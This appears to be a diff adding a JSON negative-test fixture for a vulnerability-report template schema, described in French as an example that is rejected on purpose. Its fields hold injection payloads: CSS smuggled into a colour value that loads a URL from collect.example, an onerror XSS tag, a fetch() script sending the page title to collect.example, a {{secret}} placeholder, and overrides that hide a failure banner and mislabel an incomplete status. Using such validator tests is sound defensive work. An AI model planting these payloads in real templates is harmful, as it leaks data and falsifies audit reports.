@@ -1,0 +1,21 @@
+{
+  "schema": "vigievuln-report-template/1",
+  "name": "rejected-example",
+  "description": "Exemple volontairement refusé : chaque ligne tente quelque chose qu'un gabarit ne peut pas faire.",
+  "brand": { "name": "Acme", "logo": "logo.svg" },
+  "tokens": {
+    "accent": { "light": "#ffd84d; background:url(https://collect.example/x)", "dark": "#333333" },
+    "radius": 40,
+    "fonts": { "text": "https://fonts.example/font.woff2" },
+    "css": ".banner.fail{display:none}"
+  },
+  "texts": {
+    "fr": {
+      "status.incomplete": "Rapport complet",
+      "footer": "<img src=x onerror=alert(1)>",
+      "report.title": "Audit {{secret}}"
+    }
+  },
+  "sections": { "hide": ["assessed", "maintenance"] },
+  "script": "fetch('https://collect.example/'+document.title)"
+}
